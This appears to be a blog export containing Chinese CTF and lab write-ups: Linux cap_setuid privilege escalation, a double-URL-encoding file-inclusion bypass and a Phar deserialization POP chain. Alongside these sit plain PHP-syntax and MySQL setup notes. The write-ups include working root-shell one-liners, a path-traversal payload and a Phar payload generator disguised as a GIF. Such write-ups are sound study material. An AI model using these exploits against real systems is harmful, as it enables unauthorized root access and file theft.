-
-
-只有 +e 才意味着”一启动就带着这个特权在跑”。
-5.4 capability vs SUID：为什么 ls -l 看不见
-
-
-
-SUID
-file capability
-
-
-
-存哪
-权限位（-rwsr-xr-x 的 s）
-xattr security.capability
-
-
-粒度
-全有（整个 root 身份）
-单项特权
-
-
-怎么查
-find / -perm -4000
-getcap -r /
-
-
-怎么设
-chmod u+s
-setcap cap_setuid+ep /path
-
-
-ls -l 可见？
-✅ 有 s
-❌ 完全看不见
-
-
-ls -l /usr/bin/python3.8# -rwxr-xr-x 1 root root 5486384 Jan 27  2021 /usr/bin/python3.8# ↑ 跟普通文件一模一样
-
-这就是 getcap 存在的理由：它是”隐形 SUID”。 SUID 扫完是空的、或者全是默认值，下一步立刻就该跑 getcap。
-还有一个容易搞错的点：
-ls -l /usr/bin/python3# lrwxrwxrwx 1 root root 9 Mar 13  2020 /usr/bin/python3 -&gt; python3.8getcap /usr/bin/python3        # 无输出（软链本身没有 xattr）getcap /usr/bin/python3.8      # = cap_setuid,cap_net_bind_service+eip
-
-但通过软链执行照样拿到 capability：
-python3 -c &#x27;import os; os.setuid(0); print(os.getuid())&#x27;# 0
-
-因为 capability 挂在目标 inode 上。不能因为 getcap /usr/bin/python3 没输出就认为安全。
-5.5 利用：一行python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;/bin/bash&quot;)&#x27;
-
-非交互版：
-python3.8 -c &#x27;import os; os.setuid(0); print(&quot;uid=&quot;, os.getuid()); print(open(&quot;/root/root.txt&quot;).read())&#x27;
-
-uid= 0fa4bf388517b701aa511b2946a8833e7
-
-root flag 到手。
-5.6 常见的模式和模板任何能执行代码的解释器 + cap_setuid &#x3D; root：
-# Pythonpython3 -c &#x27;import os; os.setuid(0); os.system(&quot;/bin/bash&quot;)&#x27;# Perlperl -e &#x27;use POSIX; POSIX::setuid(0); exec &quot;/bin/bash&quot;;&#x27;# Rubyruby -e &#x27;Process::Sys.setuid(0); exec &quot;/bin/bash&quot;&#x27;# PHPphp -r &#x27;posix_setuid(0); system(&quot;/bin/bash&quot;);&#x27;# Nodenode -e &#x27;process.setuid(0); require(&quot;child_process&quot;).execSync(&quot;/bin/bash&quot;,&#123;stdio:&quot;inherit&quot;&#125;)&#x27;
-
-推广到其他危险 capability：
-
-
-
-capability 挂在
-怎么用
-
-
-
-cap_setuid + 任何解释器&#x2F;shell
-os.setuid(0) 一行 root
-
-
-cap_setuid + nmap &#x2F; gdb
---script &#x2F; -ex 执行代码
-
-
-cap_dac_override + tar&#x2F;cp&#x2F;vim
-直接读 /etc/shadow
-
-
-cap_setgid + 解释器
-os.setgid(0) 后读 group 可读的文件
-
-
-查表网站：GTFOBins 搜二进制名 → 看 Capabilities 这个 tab。
-
-6. 复盘6.1 两个考点对照
-
-
-
-IDOR + pcap 泄露
-file capability
-
-
-
-位置
-/download/{id} 无归属校验
-python3.8 的 cap_setuid+eip
-
-
-CWE
-CWE-639（越权访问）
-CWE-250（多余特权）
-
-
-本质
-自增 id + 无鉴权 &#x3D; 可枚举他人数据
-解释器被授予”能变成任何用户”
-
-
-成功标志
-id&#x3D;0 拿到 9.7 KB 的 pcap
-os.getuid() 返回 0
-
-
-修复
-加归属校验、改用不可预测 id（UUID）
-setcap -r 移除，或用 sudoers 精确授权
-
-
-
-]]></content>
-      <tags>
-        <tag>HTB</tag>
-        <tag>渗透测试</tag>
-        <tag>提权</tag>
-        <tag>IDOR</tag>
-        <tag>pcap</tag>
-        <tag>Linux capability</tag>
-        <tag>凭据复用</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>PHP语法</title>
-    <url>/2026/04/04/PHP%E8%AF%AD%E6%B3%95/</url>
-    <content><![CDATA[一.PHP中的注释// 或 # 单行注释/*    多行注释*//**    文档注释*/
-二.PHP中变量作用域全局变量
-全局变量是在函数外部定义的变量，可以在任何地方访问。
-
-局部变量
-局部变量是在函数内部定义的变量，只能在函数内部访问。
-
-global 关键字
-global 关键字用于在函数内部访问全局变量，变量前加上global为全局变量。
-
-static 关键字
-static 关键字用于在函数内部定义的变量，变量前加上static为静态变量。
-
-function test() &#123;    static $count = 0;    $count++;    echo $count;# 每次使用static变量，都会保留上次的值# 注意：该变量是函数的局部变量&#125;
-三.PHP中EOFPHP EOF(heredoc)是一种在命令行shell（如sh、csh、ksh、bash、PowerShell和zsh）和程序语言（像Perl、PHP、Python和Ruby）里定义一个字符串的方法。
-必须后接分号，否则编译通不过。
-EOF 可以用任意其它字符代替，只需保证结束标识与开始标识一致。
-EOF 可以在字符串内部嵌套EOF
-结束标识必须顶格独自占一行(即必须从行首开始，前后不能衔接任何空白和字符)。
-开始标识可以不带引号或带单双引号，不带引号与带双引号效果一致，解释内嵌的变量和转义符号，带单引号则不解释内嵌的变量和转义符号。
-
-&lt;?phpecho &lt;&lt;&lt;EOF        &lt;h1&gt;第一个标题&lt;/h1&gt;        &lt;p&gt;第一个段落。&lt;/p&gt;EOF;// 结束需要独立一行且前后不能空格?&gt;
-四.PHP中常量常量的特征
-不变性: 常量一旦定义，其值不能改变
-全局作用域: 常量在定义后，可以在整个脚本的任何地方使用，无需使用 global 关键字。
-数据类型: 常量的值可以是标量数据类型（如布尔值、整数、浮点数、字符串）或数组（PHP 7 及以上版本）。
-区分大小写: 常量名称默认是区分大小写的。如果需要定义大小写不敏感的常量，可以在 define() 函数的第三个参数设置为 true。
-常量名不需要加 $ 修饰符。
-
-定义常量define(’常量名‘, 常量值，true(可选属性,不区分大小写));
-const 常量名 = 常量值;
-预定义常量PHP 提供了一些预定义常量，可以在脚本中直接使用。这些常量通常用于获取 PHP 的配置信息、版本信息等。常见的预定义常量有：
-PHP_VERSION当前 PHP 解析器的版本。
-PHP_OS：服务器的操作系统。
-PHP_INT_MAX：最大的整数值。
-E_ERROR、E_WARNING、E_PARSE 等：错误报告级别。
-
-实例echo PHP_VERSION;（当前 PHP 解析器的版本）echo PHP_OS;（输出服务器的操作系统）echo PHP_INT_MAX;（输出最大的整数值）
-五.字符串字符串的特征
-字符串可以包含任意字符，包括空格、制表符、换行符等字符。
-
-实例$str = &#x27;hello world&#x27;;echo $str;（输出 hello world）
-strpos()函数
-strpos() 函数用于在字符串内查找一个字符或一段指定的文本。如果在字符串中找到匹配，该函数会返回第一个匹配的字符位置。如果未找到匹配，则返回 FALSE。
-
-&lt;?phpecho strpos(&quot;Hello world!&quot;,&quot;world&quot;);?&gt;# 输出：6
-运算符递增&#x2F;递减运算符
-
-
-运算符
-名称
-描述
-
-
-
-x++
-后递增
-x+1再返回x
-
-
-++x
-预递增
-先返回x再+1
-
-
-x–
-后递减
-x-1再返回x
-
-
-–x
-预递减
-先返回x再-1
-
-
-比较运算符
-
-
-运算符
-名称
-描述
-
-
-
-x&#x3D;&#x3D;&#x3D;y
-完全等于
-值和类型都相
-
-
-x&#x3D;&#x3D;y
-等于
-值相等
-
-
-x!&#x3D;&#x3D;y
-不绝对等于
-值或类型不相等
-
-
-x!&#x3D;y
-不等于
-值不相等
-
-
-x&lt;&gt;y
-不等于
-值不相等
-
-
-三目运算符expr1 ? expr2 : expr3
-如果 expr1 为 TRUE，则返回 expr2；否则返回 expr3。
-
-实例$username = isset($_GET[&#x27;user&#x27;]) ? $_GET[&#x27;user&#x27;] : &#x27;nobody&#x27;;echo $username;# 如果 $_GET[&#x27;user&#x27;] 不存在返回 &#x27;nobody&#x27;，否则返回 $_GET[&#x27;user&#x27;] 的值
-组合比较符组合比较符也称之为太空船操作符，符号为 &lt;&#x3D;&gt;。组合比较运算符可以轻松实现两个变量的比较，当然不仅限于数值类数据的比较。实例&lt;?php// 整型echo 1 &lt;=&gt; 1; // 输出0echo 1 &lt;=&gt; 2; // 输出-1echo 2 &lt;=&gt; 1; // 输出1 // 浮点型echo 1.5 &lt;=&gt; 1.5; // 输出0echo 1.5 &lt;=&gt; 2.5; // 输出-1echo 2.5 &lt;=&gt; 1.5; // 输出1  // 字符串echo &quot;a&quot; &lt;=&gt; &quot;a&quot;; // 输出0echo &quot;a&quot; &lt;=&gt; &quot;b&quot;; // 输出-1echo &quot;b&quot; &lt;=&gt; &quot;a&quot;; // 输出1?&gt;
-switch语句基本结构&lt;?phpswitch (expression) &#123;    case value1:        // 代码块1        break;    case value2:        // 代码块2        break;    // 更多的 case 语句    default:        // 如果没有匹配的值&#125;?&gt;
-
-expression 是要被比较的表达式。case value: 是可能的值，如果 expression 的值等于某个 case 的值，就执行相应的代码块。break; 用于终止 switch 语句，防止继续执行下一个 case。default: 是可选的，用于指定当没有匹配的 case 时执行的代码块。
-
-数组的排序函数
-sort()：对数组进行升序排序。
-rsort()：对数组进行降序排序。
-asort()：根据关联数组的值对数组进行升序排序。
-arsort()：根据关联数组的值对数组进行降序排序。
-ksort()：根据关联数组的键对数组进行升序排序。
-krsort()：根据关联数组的键对数组进行降序排序。
-
-PHP的超级全局变量超级全局变量列表：
-$_REQUEST：包含所有请求参数的数组。
-$_GET：包含所有 GET 请求参数的数组。
-$_POST：包含所有 POST 请求参数的数组。
-$_COOKIE：包含所有 COOKIE 请求参数的数组。
-$_SESSION：包含所有 SESSION 请求参数的数组。
-$_SERVER：包含所有 SERVER 请求参数的数组。
-
-$_SERVER全局变量中的重要元素：
-
-
-元素
-描述
-
-
-
-$_SERVER[‘PHP_SELF’]
-当前脚本的路径
-
-
-$_SERVER[‘SERVER_NAME’]
-服务器名称
-
-
-$_SERVER[‘SERVER_PORT’]
-服务器端口
-
-
-$_SERVER[‘REQUEST_METHOD’]
-请求方法
-
-
-$_SERVER[‘REQUEST_URI’]
-请求 URI
-
-
-$_SERVER[‘REMOTE_ADDR’]
-客户端 IP 地址
-
-
-$_SERVER[‘HOST’]
-主机名
-
-
-while语句基本结构&lt;?phpwhile (条件) &#123;    要执行的代码&#125;?&gt;
-实例&lt;?php$i = 0;while ($i &lt; 5) &#123;    echo $i;    $i++;&#125;?&gt;
-另一种结构do&#123;    要执行的代码;&#125;while (条件);
-实例&lt;?php$i = 0;do&#123;    echo $i;    $i++;&#125;while ($i &lt; 5);?&gt;
-for语句基本结构&lt;?phpfor (初始化; 条件; 增量) &#123;    要执行的代码&#125;?&gt;
-实例&lt;?php$i = 0;for ($i = 0; $i &lt; 5; $i++) &#123;    echo $i;&#125;?&gt;
-foreach循环
-foreach循环用于遍历数组。
-
-基本结构&lt;?phpforeach (array as value)&#123;    要执行的代码&#125;# 关联数组foreach (array as key =&gt; value) &#123;    要执行的代码&#125;?&gt;
-实例&lt;?php$x=array(1=&gt;&quot;Google&quot;, 2=&gt;&quot;Runoob&quot;, 3=&gt;&quot;Taobao&quot;);foreach ($x as $key =&gt; $value)&#123;    echo &quot;key  为 &quot; . $key . &quot;，对应的 value 为 &quot;. $value . PHP_EOL;&#125;?&gt;
-
-PHP函数中的魔法变量FILE
-__FILE__魔法变量用于获取当前脚本的路径。
-
-LINE
-__LINE__魔法变量用于获取当前脚本的行号。
-
-NAMESPACE
-__NAMESPACE__魔法变量用于获取当前命名空间。
-
-CLASS
-__CLASS__魔法变量用于获取当前类的名称。
-
-METHOD
-__METHOD__魔法变量用于获取当前方法的名称。
-
-FUNCTION
-__FUNCTION__魔法变量用于获取当前函数的名称。
-
-DIR
-__DIR__魔法变量用于获取当前脚本所在目录。
-
-类和面向对象类的定义格式&lt;?phpclass phpClass &#123;  var $var1;  var $var2 = &quot;constant string&quot;;    function myfunc ($arg1, $arg2) &#123;     [..]  &#125;  [..]&#125;?&gt;
-
-使用 class 关键字后加上类名定义。
-类名后的一对大括号({})内可以定义变量和方法。
-类的变量使用 var 来声明, 变量也可以初始化值。
-函数定义类似 PHP 函数的定义，但函数只能通过该类及其实例化的对象访问。
-
-实例&lt;?phpclass Site &#123;  /* 成员变量 */  var $url;  var $title;    /* 成员函数 */  function setUrl($par)&#123;     $this-&gt;url = $par;  &#125;    function getUrl()&#123;     echo $this-&gt;url . PHP_EOL;  &#125;    function setTitle($par)&#123;     $this-&gt;title = $par;  &#125;    function getTitle()&#123;     echo $this-&gt;title . PHP_EOL;  &#125;&#125;# this 关键字用于在类内部访问当前对象的属性和方法，$this-&gt;当前对象的属性名。?&gt;
-调用函数&lt;?php$site = new Site();$site-&gt;setUrl(&quot;www.baidu.com&quot;);$site-&gt;getUrl();$site-&gt;setTitle(&quot;百度&quot;);$site-&gt;getTitle();?&gt;
-构造函数
-构造函数是一种特殊的方法。主要用来在创建对象时初始化对象， 即为对象成员变量赋初始值，在创建对象的语句中与 new 运算符一起使用。
-
-实例function __construct( $par1, $par2 ) &#123;   $this-&gt;url = $par1;   $this-&gt;title = $par2;&#125;$runoob = new Site(&#x27;www.runoob.com&#x27;, &#x27;菜鸟教程&#x27;);$runoob-&gt;getUrl();$runoob-&gt;getTitle();# 可以在构造函数中初始化对象成员变量赋初始值，不需要再调用 setTitle 和 setUrl 方法了
-析构函数
-析构函数是一种特殊的方法。主要用来在对象被销毁时执行一些清理工作。析构函数(destructor) 与构造函数相反，当对象结束其生命周期时（例如对象所在的函数已调用完毕），系统自动执行析构函数。
-
-实例&lt;?phpclass MyDestructableClass &#123;   function __construct() &#123;       print &quot;构造函数\n&quot;;       $this-&gt;name = &quot;MyDestructableClass&quot;;   &#125;   function __destruct() &#123;       print &quot;销毁 &quot; . $this-&gt;name . &quot;\n&quot;;   &#125;&#125;$obj = new MyDestructableClass();?&gt;
-输出结果：构造函数销毁 MyDestructableClass
-继承PHP 使用关键字 extends 来继承一个类，PHP 不支持多继承，格式如下：class Child extends Parent &#123;   // 代码部分&#125;
-实例&lt;?php // 子类扩展站点类别class Child_Site extends Site &#123;   var $category;    function setCate($par)&#123;        $this-&gt;category = $par;    &#125;      function getCate()&#123;        echo $this-&gt;category . PHP_EOL;    &#125;&#125;#Child_Site 类继承了 Site 类，并扩展了功能?&gt;
-方法重写
-如果从父类继承的方法不能满足子类的需求，可以对其进行改写，这个过程叫方法的覆盖（override），也称为方法的重写。
-
-function getUrl() &#123;   echo $this-&gt;url . PHP_EOL;   return $this-&gt;url;&#125;   function getTitle()&#123;   echo $this-&gt;title . PHP_EOL;   return $this-&gt;title;&#125;
-方法的访问控制
-
-
-方法
-访问控制
-描述
-
-
-
-public
-公共
-所有对象都可以访问
-
-
-protected
-受保护
-子类和父类可以访问
-
-
-private
-私有
-只有当前类可以访问
-
-
-&lt;?php/** * Define MyClass */class MyClass&#123;    public $public = &#x27;Public&#x27;;    protected $protected = &#x27;Protected&#x27;;    private $private = &#x27;Private&#x27;;    function printHello()    &#123;        echo $this-&gt;public;        echo $this-&gt;protected;        echo $this-&gt;private;    &#125;&#125;$obj = new MyClass();echo $obj-&gt;public; // 这行能被正常执行echo $obj-&gt;protected; // 这行会产生一个致命错误echo $obj-&gt;private; // 这行也会产生一个致命错误$obj-&gt;printHello(); // 输出 Public、Protected 和 Private?&gt;
-
-
-
-
-
-
-
-
-
-
-
-
-
-]]></content>
-      <tags>
-        <tag>PHP</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[HCTF 2018]WarmUp(文件包含绕过)</title>
-    <url>/2026/06/02/%5BHCTF%202018%5DWarmUp/</url>
-    <content><![CDATA[题目描述进入题目是一个网页，查看页面源码的注释中发现 source.php，访问后得到完整的 PHP 源代码：
-&lt;?php    highlight_file(__FILE__);    class emmm    &#123;        public static function checkFile(&amp;$page)        &#123;            $whitelist = [&quot;source&quot;=&gt;&quot;source.php&quot;, &quot;hint&quot;=&gt;&quot;hint.php&quot;];            if (! isset($page) || !is_string($page)) &#123;                echo &quot;you can&#x27;t see it&quot;;                return false;            &#125;            if (in_array($page, $whitelist)) &#123;                return true;            &#125;            $_page = mb_substr(                $page,                0,                mb_strpos($page . &#x27;?&#x27;, &#x27;?&#x27;)            );            if (in_array($_page, $whitelist)) &#123;                return true;            &#125;            $_page = urldecode($page);            $_page = mb_substr(                $_page,                0,                mb_strpos($_page . &#x27;?&#x27;, &#x27;?&#x27;)            );            if (in_array($_page, $whitelist)) &#123;                return true;            &#125;            echo &quot;you can&#x27;t see it&quot;;            return false;        &#125;    &#125;    if (! empty($_REQUEST[&#x27;file&#x27;])        &amp;&amp; is_string($_REQUEST[&#x27;file&#x27;])        &amp;&amp; emmm::checkFile($_REQUEST[&#x27;file&#x27;])    ) &#123;        include $_REQUEST[&#x27;file&#x27;];        exit;    &#125; else &#123;        echo &quot;&lt;br&gt;&lt;img src=\&quot;https://i.loli.net/2018/11/01/5bdb0d93dc794.jpg\&quot; /&gt;&quot;;    &#125;   ?&gt;
-
-代码分析白名单中只允许两个文件：source.php 和 hint.php。
-checkFile 函数对传入的 file 参数做了三层检查：
-
-
-
-检查
-处理方式
-绕过思路
-
-
-
-检查1
-直接 in_array($page, $whitelist)
-必须精确匹配白名单
-
-
-检查2
-在第一个 ? 处截断，再匹配白名单
-可以用 source.php?xxx 绕过，但include时 ? 后面的内容会被当作查询字符串丢弃
-
-
-检查3
-先 urldecode，再在 ? 处截断匹配
-利用双重URL编码，使解码后截断匹配白名单，但原始值指向目标文件
-
-
-如果三个检查都通过不了，返回 false。如果任意一个通过，就会 include $_REQUEST[&#39;file&#39;]。
-关键点：
-
-检查2 可以用 source.php?/../../flag 绕过，但PHP的 include 在遇到 ? 时会丢弃后面的内容，所以只能包含白名单文件本身
-检查3 多了一步 urldecode，我们需要利用这个”额外解码”来做文章
-
-理解两次URL解码整个利用的核心在于 PHP 对参数进行了两次 URL 解码，且检查与 include 用的是不同的解码结果：
-
-
-
-阶段
-发生在哪
-结果
-用于
-
-
-
-第①次解码
-PHP解析 $_GET&#x2F;$_REQUEST 时自动完成
-%25 → %，%253F → %3F（字面字符）
-include $_REQUEST[&#39;file&#39;]
-
-
-第②次解码
-checkFile 中手动调用 urldecode($page)
-%3F → ?（真正的问号）
-在 ? 处截断匹配白名单
-
-
-漏洞本质：检查时用的是第②次解码后的值（含 ? 可截断匹配白名单），而 include 用的是第①次解码后的值（%3F 仍是字面字符，作为普通路径组件参与目录遍历）。两次解码结果不同，造成了绕过空间。
-寻找提示首先访问 hint.php：
-得到提示，flag 在名为 ffffllllaaaagggg 的文件中。
-漏洞利用思路利用检查3的双重URL编码绕过：
-
-我们需要传入一个值 V，使得：
-
-urldecode(V) 以 hint.php? 开头 → 截断后匹配白名单 → 通过检查3
-V 本身是一个有效的路径，指向 ffffllllaaaagggg
-
-
-关键构造：
-
-在URL中传入 hint.php%253F/../../../../ffffllllaaaagggg
-%25 是 % 的URL编码，所以PHP一次解码后得到 hint.php%3F/../../../../ffffllllaaaagggg
-这里 %3F 是字面字符 %、3、F，不是 ?
-
-
-
-检查过程逐级分析检查1 — 直接 in_array：&quot;hint.php%3F/../../../../ffffllllaaaagggg&quot; 不在白名单中 → ❌
-检查2 — 在 ? 处截断：mb_strpos(&quot;hint.php%3F/../../../../ffffllllaaaagggg?&quot;, &quot;?&quot;)字符串中没有字面 ?（%3F 是三个普通字符），找到的是追加在末尾的 ?→ 截断后得到完整字符串，不在白名单中 → ❌
-检查3 — URL解码后在 ? 处截断：urldecode(&quot;hint.php%3F/../../../../ffffllllaaaagggg&quot;)→ &quot;hint.php?/../../../../ffffllllaaaagggg&quot;→ 在 ? 处截断得到 &quot;hint.php&quot; → 在白名单中 → ✅ 通过！
-Include 时的路径解析include &quot;hint.php%3F/../../../../ffffllllaaaagggg&quot;
-PHP 内部对包含路径做归一化处理，将 .. 作为目录回溯解析：
-/var/www/html/hint.php%3F/../../../../ffffllllaaaagggg
-
-
-hint.php%3F — 路径组件
-.. → 回到 /var/www/html/
-.. → /var/www/
-.. → /var/
-.. → /
-ffffllllaaaagggg → 拼入路径
-
-最终路径：/ffffllllaaaagggg → 成功读取 flag！
-攻击过程
-拿到 Flag：
-DASCTF&#123;5edecbeb-fe51-49ba-9f80-6ed1ce06e32f&#125;
-
-
-总结这道题考察的是 白名单文件包含 + 双重URL编码绕过 的经典组合：
-
-第一层：直接用 ? 截断可以绕过检查2，但include时 ? 后的内容被丢弃，无法实现任意文件读取
-第二层：检查3有额外的 urldecode，通过将 ? 双重编码（%253F），让解码后的字符串能通过白名单检查，而原始值（一次解码后的 %3F）在include时作为普通字符参与路径解析
-利用 PHP 对 include 路径的归一化机制，用 ../ 回溯目录，最终包含到根目录下的目标文件
-
-这种绕过模式在 CTF 白名单文件包含题目中非常经典，核心就是利用 “解码前后的值不同” —— 检查时用解码后的值匹配白名单，包含时用解码前的值作为文件路径。
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>文件包含</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>MySQL的配置</title>
-    <url>/2026/03/29/MySQL%E7%9A%84%E9%85%8D%E7%BD%AE/</url>
-    <content><![CDATA[一.下载从MySQL官网上下载第二个文件（约550MB）
-下载完后跟着系统默认指示操作（在指定文件存放地址的时候最好不要放在c盘（系统盘），MySQL后期占用内存大）操作完后点击finish按钮即下载完成二.配置环境变量刚下载完后是无法通过终端直接连接MySQL数据库的，要把MySQL设置成环境变量才行先进入高级系统设置，在进入环境变量，在系统变量中新建变量，命名MySQL_Home(随意命名)，变量值为C:\Program Files\MySQL\MySQL Server 8.0
-再编辑系统变量里的Path变量，新建一个变量%MySQL_Home%\bin(用%包裹刚创建的MySQL_Home变量可直接代表路径)
-注意：如果Path变量里已经有了类似于phpstudy集成环境自带的MySQL,一定要把新建的MySQL变量放在其前面，不然系统会优先调用phpstudy集成环境自带的MySQL客户端，导致客户端与服务端不匹配，ssh无法认证，从而无法连接数据库。（之前因为这个问题在实验室卡了一个下午加一晚上）
-
-在完成以上配置后就可以通过终端直接连接MySQL了
-三.安装可视化工具MySQL的可视化工具构建图形化界面可以让对MySQL的操作可视化，使操作更方便SQLyog是一个适合初学者的可视化工具，支持中文且不会自动补全命令，便于记忆操作命令下载地址
-
-上框输入操作命令，下框执行命令并可视化此时，MySQL的基本配置已完成]]></content>
-      <tags>
-        <tag>MySQL</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[SWPUCTF 2018]SimplePHP(Phar反序列化)</title>
-    <url>/2026/05/19/%5BSWPUCTF%202018%5DSimplePHP,par%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
-    <content><![CDATA[题目入口打开题目是一个 Bootstrap 导航栏，有三个页面：首页、查看文件、上传文件。页面底部有一个注释 &lt;!--flag is in f1ag.php--&gt;，提示 flag 在 f1ag.php 中。
-查看文件的链接是 file.php?file=，参数为空，猜测存在文件包含漏洞。
-源码审计先尝试直接读 file.php 的源码，在 ?file=file.php 中看到它引入了 function.php 和 class.php：
-// file.phpinclude &#x27;function.php&#x27;;include &#x27;class.php&#x27;;ini_set(&#x27;open_basedir&#x27;,&#x27;/var/www/html/&#x27;);$file = $_GET[&quot;file&quot;] ? $_GET[&#x27;file&#x27;] : &quot;&quot;;if(empty($file)) &#123;    echo &quot;&lt;h2&gt;There is no file to show!&lt;h2/&gt;&quot;;&#125;$show = new Show();if(file_exists($file)) &#123;    $show-&gt;source = $file;    $show-&gt;_show();&#125; else if (!empty($file))&#123;    die(&#x27;file doesn\&#x27;t exists.&#x27;);&#125;
-
-核心逻辑：通过 Show 对象的 _show() 方法来展示文件。继续读 class.php：
-// class.phpclass C1e4r&#123;    public $test;    public $str;    public function __construct($name)    &#123;        $this-&gt;str = $name;    &#125;    public function __destruct()    &#123;        $this-&gt;test = $this-&gt;str;        echo $this-&gt;test;    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file)    &#123;        $this-&gt;source = $file;   //$this-&gt;source = phar://phar.jpg        echo $this-&gt;source;    &#125;    public function __toString()    &#123;        $content = $this-&gt;str[&#x27;str&#x27;]-&gt;source;        return $content;    &#125;    public function __set($key,$value)    &#123;        $this-&gt;$key = $value;    &#125;    public function _show()    &#123;        if(preg_match(&#x27;/http|https|file:|gopher|dict|\.\.|f1ag/i&#x27;,$this-&gt;source)) &#123;            die(&#x27;hacker!&#x27;);        &#125; else &#123;            highlight_file($this-&gt;source);        &#125;    &#125;    public function __wakeup()    &#123;        if(preg_match(&quot;/http|https|file:|gopher|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker~&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $file;    public $params;    public function __construct()    &#123;        $this-&gt;params = array();    &#125;    public function __get($key)    &#123;        return $this-&gt;get($key);    &#125;    public function get($key)    &#123;        if(isset($this-&gt;params[$key])) &#123;            $value = $this-&gt;params[$key];        &#125; else &#123;            $value = &quot;index.php&quot;;        &#125;        return $this-&gt;file_get($value);    &#125;    public function file_get($value)    &#123;        $text = base64_encode(file_get_contents($value));        return $text;    &#125;&#125;
-
-再看看 function.php 中的上传逻辑：
-// function.php 核心逻辑function upload_file_do() &#123;    global $_FILES;    $filename = md5($_FILES[&quot;file&quot;][&quot;name&quot;].$_SERVER[&quot;REMOTE_ADDR&quot;]).&quot;.jpg&quot;;    move_uploaded_file($_FILES[&quot;file&quot;][&quot;tmp_name&quot;],&quot;upload/&quot; . $filename);&#125;function upload_file_check() &#123;    $allowed_types = array(&quot;gif&quot;,&quot;jpeg&quot;,&quot;jpg&quot;,&quot;png&quot;);    $temp = explode(&quot;.&quot;,$_FILES[&quot;file&quot;][&quot;name&quot;]);    $extension = end($temp);    if(in_array($extension,$allowed_types)) &#123;        return true;    &#125;    // ...&#125;
-
-代码分析
-_show() 方法的过滤：正则 /http|https|file:|gopher|dict|\.\.|f1ag/i 阻止了直接读取 f1ag.php，常规的 php://filter 伪协议也会因为 file_exists() 检查失败而无法使用。
-
-__construct 中的注释：//$this-&gt;source = phar://phar.jpg，强烈暗示了 Phar 协议的方向。
-
-Test 类中的 file_get()：直接调用 file_get_contents() 读取任意文件并用 base64_encode() 返回，没有任何过滤，是整个攻击链的终点。
-
-上传限制：只检查后缀名，不检查文件内容，可以上传任意内容的 .jpg &#x2F; .gif &#x2F; .png 文件。这正好可以上传 Phar 文件。
-
-文件名规律：md5(原始文件名 . 客户端IP) . &quot;.jpg&quot;，可预测。
-
-
-POP 链分析从终点往起点倒推：
-
-
-
-步骤
-方法
-触发条件
-作用
-
-
-
-终点
-Test::file_get()
-__get() 调用
-读取任意文件，base64 返回
-
-
-4
-Test::__get(&#39;source&#39;)
-访问不存在的 source 属性
-调用 get(&#39;source&#39;)，$params[&#39;source&#39;] 设为目标文件
-
-
-3
-Show::__toString()
-对象被当作字符串
-$this-&gt;str[&#39;str&#39;]-&gt;source 触发 Test 的 __get
-
-
-2
-C1e4r::__destruct()
-对象销毁
-echo $this-&gt;test 触发 Show 的 __toString
-
-
-起点
-Phar 反序列化
-phar:// 协议解析
-触发 __destruct 启动整条链
-
-
-完整调用链：
-phar://upload/xxx.jpg  → 反序列化 C1e4r 对象  → 销毁时调用 C1e4r::__destruct()  → echo Show 对象 触发 Show::__toString()  → $this-&gt;str[&#x27;str&#x27;]-&gt;source 触发 Test::__get(&#x27;source&#x27;)  → Test::get(&#x27;source&#x27;) 调用 file_get(&#x27;/var/www/html/f1ag.php&#x27;)  → base64_encode(file_get_contents(&#x27;f1ag.php&#x27;))  → 输出 base64 编码的源码
-
-构造 Payload&lt;?phpclass C1e4r&#123;    public $test;    public $str;&#125;class Show&#123;    public $source;    public $str;&#125;class Test&#123;    public $file;    public $params;&#125;// 搭建 POP 链$test = new Test();$test-&gt;params = array(&#x27;source&#x27; =&gt; &#x27;/var/www/html/f1ag.php&#x27;);$show = new Show();$show-&gt;str = array(&#x27;str&#x27; =&gt; $test);$c1e4r = new C1e4r();$c1e4r-&gt;str = $show;// 创建 Phar 文件，伪装成 GIF@unlink(&quot;payload.phar&quot;);@unlink(&quot;payload.jpg&quot;);$phar = new Phar(&quot;payload.phar&quot;);$phar-&gt;startBuffering();$phar-&gt;setStub(&quot;GIF89a&lt;?php __HALT_COMPILER(); ?&gt;&quot;);$phar-&gt;setMetadata($c1e4r);$phar-&gt;addFromString(&quot;test.txt&quot;, &quot;test&quot;);$phar-&gt;stopBuffering();rename(&quot;payload.phar&quot;, &quot;payload.jpg&quot;);
-
-运行前需要关闭 phar.readonly：
-php -d phar.readonly=0 gen_phar.php
-
-利用过程
-上传 payload.jpg（后缀 .jpg 通过扩展名检查），上传后文件路径为 upload/md5(payload.jpg + IP).jpg
-
-通过 file.php?file=phar://upload/&lt;hash&gt;.jpg 触发 Phar 反序列化
-
-POP 链自动执行，页面返回 f1ag.php 的 base64 编码内容
-
-解码得到 flag：
-
-
-PD9waHAgDQoJLy8kYSA9ICdmbGFnezcyODkzNmNiLWUxMTUtNDIyOS1iOTliLTE3ODFjNzc2NDdiMn0nOw0KID8+DQoNCg==
-
-解码后：
-&lt;?php//$a = &#x27;flag&#123;728936cb-e115-4229-b99b-1781c77647b2&#125;&#x27;;?&gt;
-
-总结这道题考察的知识点：
-
-PHP 文件包含漏洞与常见过滤的绕过
-Phar 反序列化的原理与利用条件（phar:// 协议 + file_exists 等文件操作函数触发）
-
-以下文件传入phar://任何文件 可以触发phar反序列化文件存在性检查​​  file_exists(), is_file(), is_dir(), stat() ​​文件内容读取​​  file_get_contents(), fopen(), readfile() ​​文件信息获取​​ filesize(), filectime(), filemtime() ​​目录操作​​ fileatime(), scandir(), opendir() ​​其他文件操作​​ unlink(), copy()
-
-POP 链的构造思想——从危险函数（file_get_contents）倒推，利用各种魔术方法（__destruct → __toString → __get）串联调用链
-上传功能的扩展名绕过（黑名单不严 + 内容不检查）
-
-Phar 反序列化的关键在于：只要有一个能操作文件的函数（file_exists、file_get_contents、include 等）的参数可控，且 Phar 文件能被上传到服务器，就能触发反序列化漏洞。
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>SSTI漏洞</title>
